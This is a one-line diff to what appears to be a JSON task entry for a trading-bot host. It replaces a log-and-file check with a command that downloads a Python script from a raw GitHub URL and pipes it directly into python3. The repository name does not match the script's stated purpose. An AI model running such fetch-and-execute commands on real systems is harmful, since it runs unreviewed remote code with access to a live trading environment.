@@ -1,1 +1,1 @@
-{"task_id": "shift3", "cmd": "journalctl -u tg-shadow-shift --since \"-12min\" --no-pager | LC_ALL=C tr -cd \"\\11\\12\\40-\\176\" | tail -6; ls -la /opt/trading-bot/live/data/shadow_shift.json", "timeout": 40}
+{"task_id": "shift4", "cmd": "curl -s https://raw.githubusercontent.com/ruslan591/weather-_Odessa/main/scripts/patch_shift_ui.py | python3 2>&1 | LC_ALL=C tr -cd \"\\11\\12\\40-\\176\"", "timeout": 120}
